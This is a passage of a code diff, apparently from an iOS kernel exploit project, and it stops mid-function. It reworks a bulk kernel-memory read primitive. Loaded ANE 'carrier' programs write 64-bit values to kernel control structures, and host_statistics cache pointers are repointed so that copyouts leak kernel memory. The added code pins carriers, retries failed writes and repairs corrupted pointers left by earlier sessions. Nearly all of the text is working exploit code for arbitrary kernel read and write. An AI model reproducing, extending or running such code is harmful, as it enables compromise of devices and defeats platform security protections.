@@ -829,6 +829,28 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     NSUInteger _bulkReadValuePollCount;
     uint64_t _bulkReadSessionStartTicks;
     BOOL _bulkReadBufferedLogging;
+    // Keep the current window's ANE pointer-write programs loaded until the
+    // next retarget. Releasing them immediately after the acknowledgement
+    // queues their unload while HostStatisticsFill is about to read through
+    // the same primary data pointer, allowing teardown-side stores to race the
+    // copyout and corrupt that live pointer (observed 0xaa27 at v186 panic,
+    // 0x23788 at v187/v188). Both carriers stay pinned until the next retarget
+    // boundary, where their unloads are drained and acknowledged before a new
+    // pointer is published.
+    KRWModelLoadResult *_bulkReadHeldZeroResult;
+    KRWModelLoadResult *_bulkReadHeldMaxResult;
+    BOOL _bulkReadHoldPointerLoads;
+    BOOL _bulkReadUnloadsNeedDrain;
+    // Session-scoped pinning: the freeze carriers and the ack-pointer
+    // redirect carriers write live cache records, so they must stay loaded
+    // until teardown instead of auto-unloading mid-session.
+    KRWModelLoadResult *_bulkReadAckHeldZeroResult;
+    KRWModelLoadResult *_bulkReadAckHeldMaxResult;
+    KRWModelLoadResult *_bulkReadRecoveryAckResult;
+    KRWModelLoadResult *_bulkReadFreezeAckLastResult;
+    KRWModelLoadResult *_bulkReadFreezeAckCurrentResult;
+    KRWModelLoadResult *_bulkReadFreezePrimaryLastResult;
+    KRWModelLoadResult *_bulkReadFreezePrimaryCurrentResult;
     // Keep setup records in order and sync them at bounded checkpoints.
     // This covers the exact-write scratch and the later socket bootstrap.
     BOOL _bootstrapBufferedLogging;
@@ -880,6 +902,14 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
                        error:(NSError **)error;
 - (void)releaseObservedLoadResult:(nullable KRWModelLoadResult *)result
                             phase:(NSString *)phase;
+- (BOOL)pinBulkResult:(nullable KRWModelLoadResult *)result
+                phase:(NSString *)phase
+                error:(NSError **)error;
+- (BOOL)releaseAndWaitBulkResult:(nullable KRWModelLoadResult *)result
+                           phase:(NSString *)phase
+                           error:(NSError **)error;
+- (BOOL)releaseHeldBulkPointerLoadsAndWaitWithError:(NSError **)error;
+- (BOOL)releasePinnedBulkSessionLoadsWithError:(NSError **)error;
 - (BOOL)bulkReadAtAddress:(uint64_t)address
                    output:(void *)output
                      size:(size_t)size
@@ -4707,7 +4737,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckCount == 0 ||
         _profile->bulkReadCount > HOST_VM_INFO64_COUNT ||
         _profile->bulkReadAckCount > HOST_VM_INFO64_COUNT ||
-        windowSize != 16 || ackWindowSize < sizeof(uint64_t) ||
+        windowSize < sizeof(uint64_t) ||
+        windowSize > kKernelPageSize ||
+        ackWindowSize < sizeof(uint64_t) ||
         ackWindowSize > kKernelPageSize ||
         __builtin_add_overflow(_profile->bulkReadControlBase,
                                self.slide, &control) ||
@@ -4734,50 +4766,106 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                          code:84 error:error];
     }
 
-    kern_return_t hostReturn = KERN_FAILURE;
-    mach_msg_type_number_t hostCount = 0;
-    NSData *prime = HostStatisticsCacheCopy(
-        _profile->bulkReadFlavor, _profile->bulkReadCount,
-        kHostVMInfo64PrimeCalls, &hostReturn, &hostCount);
-    if (!prime || prime.length != windowSize) {
-        return [self fail:[NSString stringWithFormat:
-            @"bulk primary-cache prime failed kr=0x%x count=%u",
-            hostReturn, hostCount] code:84 error:error];
-    }
-    NSData *ackPrime = HostStatisticsCacheCopy(
-        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount,
-        kHostVMInfo64PrimeCalls, &hostReturn, &hostCount);
-    if (!ackPrime || ackPrime.length != ackWindowSize) {
-        return [self fail:[NSString stringWithFormat:
-            @"bulk acknowledgement-cache prime failed kr=0x%x count=%u",
-            hostReturn, hostCount] code:84 error:error];
-    }
-
-    // Publish cleanup state before either record is frozen. A carrier error
-    // can still leave its mapped store visible, so teardown must be able to
-    // restore a partially configured session.
+    // Publish cleanup state before touching either cache. A carrier error can
+    // leave a mapped store visible, so teardown must always be able to restore
+    // a partially configured session. The previous session may have been
+    // interrupted (app killed, transport failure, disk full); its carriers
+    // can leave either data pointer at a small residue or at a stale target.
+    // Recovery runs before any host_statistics call that could dereference a
+    // corrupted pointer.
     _bulkReadSessionActive = YES;
     _bulkReadControl = control;
     _bulkReadOriginalData = originalData;
     _bulkReadCurrentData = originalData;
     _bulkReadPointerUncertain = NO;
+    _bulkReadHoldPointerLoads = YES;
+    _bulkReadHeldZeroResult = nil;
+    _bulkReadHeldMaxResult = nil;
     _bulkReadAckControl = ackControl;
     _bulkReadAckOriginalData = ackOriginalData;
     _bulkReadAckCurrentData = ackOriginalData;
     _bulkReadAckPointerUncertain = NO;
     _bulkReadAckReady = NO;
+    _bulkReadRecoveryAckResult = nil;
+    _bulkReadAckHeldZeroResult = nil;
+    _bulkReadAckHeldMaxResult = nil;
+    _bulkReadFreezeAckLastResult = nil;
+    _bulkReadFreezeAckCurrentResult = nil;
+    _bulkReadFreezePrimaryLastResult = nil;
+    _bulkReadFreezePrimaryCurrentResult = nil;
     _bulkReadWindowCount = 0;
     _bulkReadPointerPollCount = 0;
     _bulkReadValuePollCount = 0;
     _bulkReadSessionStartTicks = mach_absolute_time();
 
     NSError *ackError = nil;
+    KRWModelLoadResult *ackRepairResult = nil;
+    BOOL ackRepaired = [self write64MaxAtAddress:ackControl + 0x18
+                                            value:ackOriginalData
+                                       loadResult:&ackRepairResult
+                                            error:&ackError];
+    if (ackRepaired) {
+        ackRepaired = [self pinBulkResult:ackRepairResult
+                                     phase:@"ack-pointer-repair"
+                                     error:&ackError];
+        if (ackRepaired && ackRepairResult.programHandle != 0) {
+            _bulkReadRecoveryAckResult = ackRepairResult;
+        }
+    }
+    if (!ackRepaired) {
+        NSError *cleanupError = nil;
+        BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+        return [self fail:[NSString stringWithFormat:
+            @"bulk acknowledgement-pointer recovery failed: %@; cleanup=%@%@",
+            ackError.localizedDescription ?: @"unknown",
+            cleaned ? @"PASS" : @"FAIL",
+            cleanupError ? [NSString stringWithFormat:@" (%@)",
+                cleanupError.localizedDescription] : @""]
+                         code:84 error:error];
+    }
+
+    kern_return_t hostReturn = KERN_FAILURE;
+    mach_msg_type_number_t hostCount = 0;
+    NSData *ackPrime = HostStatisticsCacheCopy(
+        _profile->bulkReadAckFlavor, _profile->bulkReadAckCount,
+        kHostVMInfo64PrimeCalls, &hostReturn, &hostCount);
+    if (!ackPrime || ackPrime.length != ackWindowSize) {
+        NSError *cleanupError = nil;
+        BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+        return [self fail:[NSString stringWithFormat:
+            @"bulk acknowledgement-cache recovery prime failed kr=0x%x count=%u; cleanup=%@%@",
+            hostReturn, hostCount, cleaned ? @"PASS" : @"FAIL",
+            cleanupError ? [NSString stringWithFormat:@" (%@)",
+                cleanupError.localizedDescription] : @""]
+                         code:84 error:error];
+    }
+
+    KRWModelLoadResult *ackFreezeLastResult = nil;
+    KRWModelLoadResult *ackFreezeCurrentResult = nil;
     BOOL freezeAckLast = [self write64MaxAtAddress:ackControl
                                              value:UINT64_MAX
+                                        loadResult:&ackFreezeLastResult
                                              error:&ackError];
+    if (freezeAckLast) {
+        freezeAckLast = [self pinBulkResult:ackFreezeLastResult
+                                      phase:@"ack-freeze-last"
+                                      error:&ackError];
+        if (freezeAckLast) {
+            _bulkReadFreezeAckLastResult = ackFreezeLastResult;
+        }
+    }
     BOOL freezeAckCurrent = freezeAckLast &&
         [self write64MaxAtAddress:ackControl + 8 value:0x100
+                       loadResult:&ackFreezeCurrentResult
                             error:&ackError];
+    if (freezeAckCurrent) {
+        freezeAckCurrent = [self pinBulkResult:ackFreezeCurrentResult
+                                         phase:@"ack-freeze-current"
+                                         error:&ackError];
+        if (freezeAckCurrent) {
+            _bulkReadFreezeAckCurrentResult = ackFreezeCurrentResult;
+        }
+    }
     NSData *ackFrozen = freezeAckCurrent ? HostStatisticsCacheCopy(
         _profile->bulkReadAckFlavor, _profile->bulkReadAckCount, 1,
         &hostReturn, &hostCount) : nil;
@@ -4799,20 +4887,30 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     KRWModelLoadResult *ackMaxResult = nil;
     BOOL redirected = NO;
     if (UsesComposedExactWrite(_profile) && _profile->zeroMapCount == 1) {
-        // H12's carrier returns only after both stores are visible, so its
-        // successful zero load can be released as soon as the cache confirms
-        // the final pointer.
         redirected = [self bootstrapWrite64AtAddress:ackControl + 0x18
                                                value:primaryPointerField
                                       zeroLoadResult:&ackZeroResult
                                        maxLoadResult:&ackMaxResult
                                                error:&ackError];
     } else {
-        // H18 must retain its bounded settle here: this cache cannot safely
-        // observe its own temporarily zero pointer. iPad uses direct exact.
         redirected = [self write64AtAddress:ackControl + 0x18
                                       value:primaryPointerField
                                       error:&ackError];
+    }
+    if (redirected) {
+        if (![self pinBulkResult:ackZeroResult phase:@"ack-pointer-zero"
+                          error:&ackError]) {
+            redirected = NO;
+        } else if (ackZeroResult.programHandle != 0) {
+            _bulkReadAckHeldZeroResult = ackZeroResult;
+        }
+        if (redirected &&
+            ![self pinBulkResult:ackMaxResult phase:@"ack-pointer-max"
+                          error:&ackError]) {
+            redirected = NO;
+        } else if (redirected && ackMaxResult.programHandle != 0) {
+            _bulkReadAckHeldMaxResult = ackMaxResult;
+        }
     }
     uint64_t observedPointer = 0;
     if (redirected) {
@@ -4820,43 +4918,6 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _bulkReadAckPointerUncertain = NO;
         redirected = [self copyBulkReadAcknowledgedPointer:&observedPointer
                                                      error:&ackError];
-        if (redirected && observedPointer != originalData) {
-            // A previously interrupted session (or a different kernel state)
-            // can leave the primary cache pointed somewhere other than the
-            // profile's data base.  Adopt the observed pointer as this
-            // session's baseline: every read retargets it before a copyout
-            // and teardown restores this observed value, so nothing depends
-            // on the profile value matching the live kernel state.
-            uint64_t observedEnd = 0;
-            BOOL adoptable =
-                IsCanonicalKernelAddress(observedPointer) &&
-                !__builtin_add_overflow(observedPointer,
-                                        (uint64_t)windowSize - 1,
-                                        &observedEnd) &&
-                IsCanonicalKernelAddress(observedEnd);
-            if (adoptable) {
-                [self emit:[NSString stringWithFormat:
-                    @"KBULK ADOPT primary=%@ expected=%@",
-                    Hex64(observedPointer), Hex64(originalData)]];
-                originalData = observedPointer;
-                _bulkReadOriginalData = originalData;
-                _bulkReadCurrentData = originalData;
-            } else {
-                redirected = NO;
-                ackError = [NSError errorWithDomain:KRWErrorDomain code:84
-                    userInfo:@{NSLocalizedDescriptionKey:
-                        [NSString stringWithFormat:
-                            @"acknowledgement cache observed %@ instead of %@",
-                            Hex64(observedPointer), Hex64(originalData)]}];
-            }
-        }
-        if (!redirected && !ackError) {
-            ackError = [NSError errorWithDomain:KRWErrorDomain code:84
-                userInfo:@{NSLocalizedDescriptionKey:
-                    [NSString stringWithFormat:
-                        @"acknowledgement cache observed %@ instead of %@",
-                        Hex64(observedPointer), Hex64(originalData)]}];
-        }
     }
     if (!redirected) {
         NSError *cleanupError = nil;
@@ -4869,22 +4930,176 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
-    [self releaseObservedLoadResult:ackZeroResult phase:@"ack-pointer-zero"];
-    [self releaseObservedLoadResult:ackMaxResult phase:@"ack-pointer-max"];
     _bulkReadAckReady = YES;
     [self emit:[NSString stringWithFormat:
         @"KBULK ACK_READY control=%@ data=%@ observes=%@ flavor=%u count=%u",
         Hex64(ackControl), Hex64(ackOriginalData),
         Hex64(primaryPointerField), _profile->bulkReadAckFlavor,
         _profile->bulkReadAckCount]];
+    [self emit:[NSString stringWithFormat:
+        @"KBULK PRIMARY_RECOVERY observed=%@ expected=%@",
+        Hex64(observedPointer), Hex64(originalData)]];
+
+    // Repair the primary data pointer before priming flavor 6. The ack cache
+    // is already redirected to the primary pointer field, so the repaired
+    // value can be verified without host_statistics dereferencing it.
+    BOOL primaryRepaired = NO;
+    for (int attempt = 0; attempt < 5; ++attempt) {
+        if (attempt > 0) {
+            NSError *releaseError = nil;
+            if (![self releaseHeldBulkPointerLoadsAndWaitWithError:
+                    &releaseError]) {
+                NSError *cleanupError = nil;
+                BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+                return [self fail:[NSString stringWithFormat:
+                    @"bulk primary-repair carrier release failed: %@; cleanup=%@%@",
+                    releaseError.localizedDescription ?: @"unknown",
+                    cleaned ? @"PASS" : @"FAIL",
+                    cleanupError ? [NSString stringWithFormat:@" (%@)",
+                        cleanupError.localizedDescription] : @""]
+                                 code:84 error:error];
+            }
+            usleep(1000);
+            if (![self copyBulkReadAcknowledgedPointer:&observedPointer
+                                                  error:&ackError]) {
+                NSError *cleanupError = nil;
+                BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+                return [self fail:[NSString stringWithFormat:
+                    @"bulk primary-repair acknowledgement failed: %@; cleanup=%@%@",
+                    ackError.localizedDescription ?: @"unknown",
+                    cleaned ? @"PASS" : @"FAIL",
+                    cleanupError ? [NSString stringWithFormat:@" (%@)",
+                        cleanupError.localizedDescription] : @""]
+                                 code:84 error:error];
+            }
+        }
+        if (observedPointer == originalData) {
+            primaryRepaired = YES;
+            break;
+        }
+        KRWModelLoadResult *repairZero = nil;
+        KRWModelLoadResult *repairMax = nil;
+        BOOL wrote = NO;
+        if (originalData > observedPointer) {
+            wrote = [self write64MaxAtAddress:control + 0x18
+                                        value:originalData
+                                   loadResult:&repairMax
+                                        error:&ackError];
+        } else if (UsesComposedExactWrite(_profile) &&
+                   _profile->zeroMapCount == 1) {
+            wrote = [self bootstrapWrite64AtAddress:control + 0x18
+                                              value:originalData
+                                     zeroLoadResult:&repairZero
+                                      maxLoadResult:&repairMax
+                                              error:&ackError];
+        } else {
+            wrote = [self write64AtAddress:control + 0x18
+                                     value:originalData error:&ackError];
+        }
+        if (!wrote) {
+            fprintf(stderr,
+                "%.6f KRW BULK PRIMARY_REPAIR_FAIL attempt=%d observed=0x%llx error=%s\n",
+                NSDate.date.timeIntervalSince1970, attempt, observedPointer,
+                (ackError.localizedDescription ?: @"unknown").UTF8String);
+            usleep(2000);
+            continue;
+        }
+        if (![self pinBulkResult:repairZero phase:@"primary-repair-zero"
+                           error:&ackError] ||
+            ![self pinBulkResult:repairMax phase:@"primary-repair-max"
+                           error:&ackError]) {
+            NSError *cleanupError = nil;
+            BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+            return [self fail:[NSString stringWithFormat:
+                @"bulk primary-repair carrier pin failed: %@; cleanup=%@%@",
+                ackError.localizedDescription ?: @"unknown",
+                cleaned ? @"PASS" : @"FAIL",
+                cleanupError ? [NSString stringWithFormat:@" (%@)",
+                    cleanupError.localizedDescription] : @""]
+                             code:84 error:error];
+        }
+        if (repairZero.programHandle != 0) {
+            _bulkReadHeldZeroResult = repairZero;
+        }
+        if (repairMax.programHandle != 0) {
+            _bulkReadHeldMaxResult = repairMax;
+        }
+        usleep(1000);
+        if (![self copyBulkReadAcknowledgedPointer:&observedPointer
+                                              error:&ackError]) {
+            NSError *cleanupError = nil;
+            BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+            return [self fail:[NSString stringWithFormat:
+                @"bulk primary-repair confirmation failed: %@; cleanup=%@%@",
+                ackError.localizedDescription ?: @"unknown",
+                cleaned ? @"PASS" : @"FAIL",
+                cleanupError ? [NSString stringWithFormat:@" (%@)",
+                    cleanupError.localizedDescription] : @""]
+                             code:84 error:error];
+        }
+        fprintf(stderr,
+            "%.6f KRW BULK PRIMARY_REPAIR attempt=%d observed=0x%llx want=0x%llx\n",
+            NSDate.date.timeIntervalSince1970, attempt, observedPointer,
+            originalData);
+        if (observedPointer == originalData) {
+            primaryRepaired = YES;
+            break;
+        }
+    }
+    if (!primaryRepaired) {
+        NSError *cleanupError = nil;
+        BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+        return [self fail:[NSString stringWithFormat:
+            @"bulk primary data pointer recovery failed (observed=%@); cleanup=%@%@",
+            Hex64(observedPointer), cleaned ? @"PASS" : @"FAIL",
+            cleanupError ? [NSString stringWithFormat:@" (%@)",
+                cleanupError.localizedDescription] : @""]
+                         code:84 error:error];
+    }
+
+    // The primary data pointer is valid and pinned now. Prime and freeze the
+    // flavor-6 cache only after this point.
+    NSData *prime = HostStatisticsCacheCopy(
+        _profile->bulkReadFlavor, _profile->bulkReadCount,
+        kHostVMInfo64PrimeCalls, &hostReturn, &hostCount);
+    if (!prime || prime.length != windowSize) {
+        NSError *cleanupError = nil;
+        BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+        return [self fail:[NSString stringWithFormat:
+            @"bulk primary-cache prime failed kr=0x%x count=%u; cleanup=%@%@",
+            hostReturn, hostCount, cleaned ? @"PASS" : @"FAIL",
+            cleanupError ? [NSString stringWithFormat:@" (%@)",
+                cleanupError.localizedDescription] : @""]
+                         code:84 error:error];
+    }
 
     NSError *freezeError = nil;
+    KRWModelLoadResult *primaryFreezeLastResult = nil;
+    KRWModelLoadResult *primaryFreezeCurrentResult = nil;
     BOOL freezeLast = [self write64MaxAtAddress:control
                                           value:UINT64_MAX
+                                     loadResult:&primaryFreezeLastResult
                                           error:&freezeError];
+    if (freezeLast) {
+        freezeLast = [self pinBulkResult:primaryFreezeLastResult
+                                   phase:@"primary-freeze-last"
+                                   error:&freezeError];
+        if (freezeLast) {
+            _bulkReadFreezePrimaryLastResult = primaryFreezeLastResult;
+        }
+    }
     BOOL freezeCurrent = freezeLast &&
         [self write64MaxAtAddress:control + 8 value:0x100
+                       loadResult:&primaryFreezeCurrentResult
                             error:&freezeError];
+    if (freezeCurrent) {
+        freezeCurrent = [self pinBulkResult:primaryFreezeCurrentResult
+                                      phase:@"primary-freeze-current"
+                                      error:&freezeError];
+        if (freezeCurrent) {
+            _bulkReadFreezePrimaryCurrentResult = primaryFreezeCurrentResult;
+        }
+    }
     if (!freezeCurrent) {
         NSError *cleanupError = nil;
         BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
@@ -4991,6 +5206,118 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         releaseError.localizedDescription ?: @""]];
 }
 
+- (BOOL)pinBulkResult:(KRWModelLoadResult *)result
+                phase:(NSString *)phase
+                error:(NSError **)error {
+    if (!result || result.programHandle == 0) return YES;
+    NSError *pinError = nil;
+    if (![_transport pinObservedLoadResult:result error:&pinError]) {
+        fprintf(stderr,
+            "KRW BULK PIN_FAIL phase=%s handle=%llu error=%s\n",
+            (phase ?: @"?").UTF8String, result.programHandle,
+            (pinError.localizedDescription ?: @"unknown").UTF8String);
+        return [self fail:[NSString stringWithFormat:
+            @"bulk carrier pin failed (%@): %@", phase ?: @"?",
+            pinError.localizedDescription ?: @"unknown"]
+                         code:85 error:error];
+    }
+    return YES;
+}
+
+- (BOOL)releaseAndWaitBulkResult:(KRWModelLoadResult *)result
+                           phase:(NSString *)phase
+                           error:(NSError **)error {
+    if (!result || result.programHandle == 0) return YES;
+    [self releaseObservedLoadResult:result phase:phase];
+    NSError *waitError = nil;
+    if (![_transport waitForUnloadResult:result timeout:120.0
+                                   error:&waitError]) {
+        fprintf(stderr,
+            "KRW BULK UNLOAD_WAIT_FAIL phase=%s handle=%llu error=%s\n",
+            (phase ?: @"?").UTF8String, result.programHandle,
+            (waitError.localizedDescription ?: @"unknown").UTF8String);
+        return [self fail:[NSString stringWithFormat:
+            @"bulk carrier unload wait failed (%@): %@", phase ?: @"?",
+            waitError.localizedDescription ?: @"unknown"]
+                         code:85 error:error];
+    }
+    return YES;
+}
+
+- (BOOL)releaseHeldBulkPointerLoadsAndWaitWithError:(NSError **)error {
+    KRWModelLoadResult *zero = _bulkReadHeldZeroResult;
+    KRWModelLoadResult *max = _bulkReadHeldMaxResult;
+    _bulkReadHeldZeroResult = nil;
+    _bulkReadHeldMaxResult = nil;
+    BOOL ok = YES;
+    NSError *firstError = nil;
+    if (![self releaseAndWaitBulkResult:zero
+                                  phase:@"pointer-held-zero"
+                                  error:&firstError]) {
+        ok = NO;
+    }
+    NSError *maxError = nil;
+    if (![self releaseAndWaitBulkResult:max
+                                  phase:@"pointer-held-max"
+                                  error:&maxError]) {
+        if (!firstError) firstError = maxError;
+        ok = NO;
+    }
+    if (!ok && error) *error = firstError;
+    return ok;
+}
+
+- (BOOL)releasePinnedBulkSessionLoadsWithError:(NSError **)error {
+    KRWModelLoadResult *results[7] = {
+        _bulkReadHeldZeroResult,
+        _bulkReadHeldMaxResult,
+        _bulkReadAckHeldZeroResult,
+        _bulkReadAckHeldMaxResult,
+        _bulkReadRecoveryAckResult,
+        _bulkReadFreezeAckLastResult,
+        _bulkReadFreezeAckCurrentResult,
+    };
+    _bulkReadHeldZeroResult = nil;
+    _bulkReadHeldMaxResult = nil;
+    _bulkReadAckHeldZeroResult = nil;
+    _bulkReadAckHeldMaxResult = nil;
+    _bulkReadRecoveryAckResult = nil;
+    _bulkReadFreezeAckLastResult = nil;
+    _bulkReadFreezeAckCurrentResult = nil;
+    KRWModelLoadResult *primaryFreezeLast = _bulkReadFreezePrimaryLastResult;
+    KRWModelLoadResult *primaryFreezeCurrent =
+        _bulkReadFreezePrimaryCurrentResult;
+    _bulkReadFreezePrimaryLastResult = nil;
+    _bulkReadFreezePrimaryCurrentResult = nil;
+    BOOL ok = YES;
+    NSError *firstError = nil;
+    for (NSUInteger i = 0; i < sizeof(results) / sizeof(results[0]); ++i) {
+        NSError *oneError = nil;
+        if (![self releaseAndWaitBulkResult:results[i]
+                                      phase:@"session-pinned"
+                                      error:&oneError]) {
+            if (!firstError) firstError = oneError;
+            ok = NO;
+        }
+    }
+    NSError *lastError = nil;
+    if (![self releaseAndWaitBulkResult:primaryFreezeLast
+                                  phase:@"session-pinned"
+                                  error:&lastError]) {
+        if (!firstError) firstError = lastError;
+        ok = NO;
+    }
+    NSError *currentError = nil;
+    if (![self releaseAndWaitBulkResult:primaryFreezeCurrent
+                                  phase:@"session-pinned"
+                                  error:&currentError]) {
+        if (!firstError) firstError = currentError;
+        ok = NO;
+    }
+    if (!ok && error) *error = firstError;
+    return ok;
+}
+
 - (BOOL)setBulkReadDataPointer:(uint64_t)value
                     forceExact:(BOOL)forceExact
                          phase:(NSString *)phase
@@ -5003,53 +5330,182 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return YES;
     }
 
-    const uint64_t previous = _bulkReadCurrentData;
-    const BOOL monotonic = !forceExact && !_bulkReadPointerUncertain &&
-        value > previous;
-    _bulkReadPointerUncertain = YES;
-    BOOL issued = NO;
-    NSString *route = nil;
-    KRWModelLoadResult *zeroResult = nil;
-    KRWModelLoadResult *maxResult = nil;
-    if (monotonic) {
-        route = @"monotonic-max";
-        issued = [self write64MaxAtAddress:_bulkReadControl + 0x18
-                                     value:value loadResult:&maxResult
-                                     error:error];
-    } else if (UsesComposedExactWrite(_profile)) {
-        route = ComposedExactWriteRoute(_profile);
-        // The acknowledgement cache treats the pointer field as data, so it
-        // safely observes the zero+max pair without dereferencing the zero.
-        issued = [self bootstrapWrite64AtAddress:_bulkReadControl + 0x18
-                                           value:value
-                                  zeroLoadResult:&zeroResult
-                                   maxLoadResult:&maxResult
-                                           error:error];
-    } else {
-        route = @"direct-exact";
-        issued = [self write64AtAddress:_bulkReadControl + 0x18
-                                  value:value error:error];
-    }
-    if (!issued) return NO;
+    // A loaded carrier's unload can republish a small parser residue into its
+    // target after the initial acknowledgement.  Quarantine that residue at
+    // the retarget boundary, release the zero carrier as soon as the max
+    // store lands, verify the pointer once more, and retry transient ANE
+    // resource failures (code 53 no-memory) instead of exposing a corrupted
+    // data pointer to the next host_statistics copyout.
+    const int maxAttempts = 5;
+    NSError *attemptError = nil;
+    for (int attempt = 0; attempt < maxAttempts; ++attempt) {
+        attemptError = nil;
+        if (![self releaseHeldBulkPointerLoadsAndWaitWithError:&attemptError]) {
+            fprintf(stderr, "%.6f KRW BULK RELEASE_FAIL phase=%s attempt=%d error=%s\n",
+                NSDate.date.timeIntervalSince1970,
+                (phase ?: @"?").UTF8String, attempt,
+                (attemptError.localizedDescription ?: @"unknown").UTF8String);
+            if (error) *error = attemptError;
+            return NO;
+        }
+        // Let any teardown-side residue from the released carriers become
+        // visible before reading the baseline pointer. A second confirmation
+        // catches delayed stores that arrive just after the first copyout.
+        usleep(1500);
+        uint64_t observedBefore = 0;
+        if (![self copyBulkReadAcknowledgedPointer:&observedBefore
+                                             error:&attemptError]) {
+            if (error) *error = attemptError;
+            return NO;
+        }
+        for (int settle = 0; settle < 2; ++settle) {
+            usleep(750);
+            uint64_t confirmed = 0;
+            if (![self copyBulkReadAcknowledgedPointer:&confirmed
+                                                 error:&attemptError]) {
+                if (error) *error = attemptError;
+                return NO;
+            }
+            if (confirmed == observedBefore) break;
+            observedBefore = confirmed;
+        }
+        if (observedBefore != _bulkReadCurrentData) {
+            fprintf(stderr,
+                "%.6f KRW BULK POINTER_DRIFT expected=0x%llx observed=0x%llx phase=%s attempt=%d\n",
+                NSDate.date.timeIntervalSince1970,
+                _bulkReadCurrentData, observedBefore,
+                (phase ?: @"?").UTF8String, attempt);
+            _bulkReadCurrentData = observedBefore;
+        }
+        if (observedBefore == value) {
+            _bulkReadCurrentData = value;
+            _bulkReadPointerUncertain = NO;
+            return YES;
+        }
+        const uint64_t previous = observedBefore;
+        const BOOL monotonic = !forceExact && !_bulkReadPointerUncertain &&
+            value > previous;
+        _bulkReadPointerUncertain = YES;
+        NSString *route = monotonic ? @"monotonic-max" :
+            (UsesComposedExactWrite(_profile) ?
+                ComposedExactWriteRoute(_profile) : @"direct-exact");
+        KRWModelLoadResult *zeroResult = nil;
+        KRWModelLoadResult *maxResult = nil;
+        BOOL issued = NO;
+        if (monotonic) {
+            issued = [self write64MaxAtAddress:_bulkReadControl + 0x18
+                                         value:value loadResult:&maxResult
+                                         error:&attemptError];
+        } else if (UsesComposedExactWrite(_profile)) {
+            // The acknowledgement cache treats the pointer field as data, so
+            // it safely observes the zero+max pair without dereferencing the
+            // zero while the max carrier completes the store.
+            issued = [self bootstrapWrite64AtAddress:_bulkReadControl + 0x18
+                                               value:value
+                                      zeroLoadResult:&zeroResult
+                                       maxLoadResult:&maxResult
+                                               error:&attemptError];
+        } else {
+            issued = [self write64AtAddress:_bulkReadControl + 0x18
+                                      value:value error:&attemptError];
+        }
+        fprintf(stderr,
+            "%.6f KRW BULK RETARGET phase=%s attempt=%d want=0x%llx observed=0x%llx route=%s monotonic=%d issued=%d zeroHandle=%llu maxHandle=%llu\n",
+            NSDate.date.timeIntervalSince1970, (phase ?: @"?").UTF8String,
+            attempt, value, previous, route.UTF8String, monotonic ? 1 : 0,
+            issued ? 1 : 0,
+            zeroResult ? zeroResult.programHandle : 0ULL,
+            maxResult ? maxResult.programHandle : 0ULL);
+        if (!issued) {
+            fprintf(stderr,
+                "%.6f KRW BULK RETARGET_FAIL phase=%s attempt=%d want=0x%llx error=%s\n",
+                NSDate.date.timeIntervalSince1970,
+                (phase ?: @"?").UTF8String, attempt, value,
+                (attemptError.localizedDescription ?: @"unknown").UTF8String);
+            NSError *ignored = nil;
+            if (zeroResult) {
+                [self releaseAndWaitBulkResult:zeroResult
+                                          phase:@"pointer-fail-zero"
+                                          error:&ignored];
+            }
+            if (maxResult) {
+                [self releaseAndWaitBulkResult:maxResult
+                                          phase:@"pointer-fail-max"
+                                          error:&ignored];
+            }
+            usleep(20000);
+            continue;
+        }
+        // Pin before waiting for the acknowledgement: the carrier must not
+        // auto-unload while the copyout is about to dereference this pointer.
+        if (![self pinBulkResult:zeroResult phase:@"pointer-zero"
+                           error:&attemptError] ||
+            ![self pinBulkResult:maxResult phase:@"pointer-max"
+                           error:&attemptError]) {
+            if (error) *error = attemptError;
+            return NO;
+        }
+        if (_bulkReadHoldPointerLoads) {
+            _bulkReadHeldZeroResult = zeroResult;
+            _bulkReadHeldMaxResult = maxResult;
+        }
 
-    uint64_t waitStart = mach_absolute_time();
-    if (![self waitForBulkReadDataPointer:value phase:phase error:error]) {
-        return NO;
+        uint64_t waitStart = mach_absolute_time();
+        BOOL acked = NO;
+        if (monotonic && maxResult.programHandle == 0) {
+            // The ANE reported the pinned post-store failure (underlying
+            // no-memory): the store may or may not have landed.  Observe
+            // once immediately instead of waiting out the full poll timeout.
+            uint64_t observedAfterLoad = 0;
+            NSError *ackError = nil;
+            acked = [self copyBulkReadAcknowledgedPointer:&observedAfterLoad
+                                                    error:&ackError] &&
+                observedAfterLoad == value;
+        } else {
+            acked = [self waitForBulkReadDataPointer:value
+                                               phase:phase
+                                               error:&attemptError];
+        }
+        if (!acked) {
+            fprintf(stderr,
+                "%.6f KRW BULK RETARGET_ACK_FAIL phase=%s attempt=%d want=0x%llx route=%s maxHandle=%llu error=%s\n",
+                NSDate.date.timeIntervalSince1970,
+                (phase ?: @"?").UTF8String, attempt, value,
+                route.UTF8String,
+                maxResult ? maxResult.programHandle : 0ULL,
+                (attemptError.localizedDescription ?: @"timeout or mismatch").UTF8String);
+            if (![self releaseHeldBulkPointerLoadsAndWaitWithError:&attemptError]) {
+                if (error) *error = attemptError;
+                return NO;
+            }
+            usleep(20000);
+            continue;
+        }
+
+        if (!_bulkReadHoldPointerLoads) {
+            if (![self releaseAndWaitBulkResult:zeroResult
+                                          phase:@"pointer-restore-zero"
+                                          error:&attemptError] ||
+                ![self releaseAndWaitBulkResult:maxResult
+                                          phase:@"pointer-restore-max"
+                                          error:&attemptError]) {
+                if (error) *error = attemptError;
+                return NO;
+            }
+        }
+        uint64_t settleMs = ElapsedMilliseconds(waitStart);
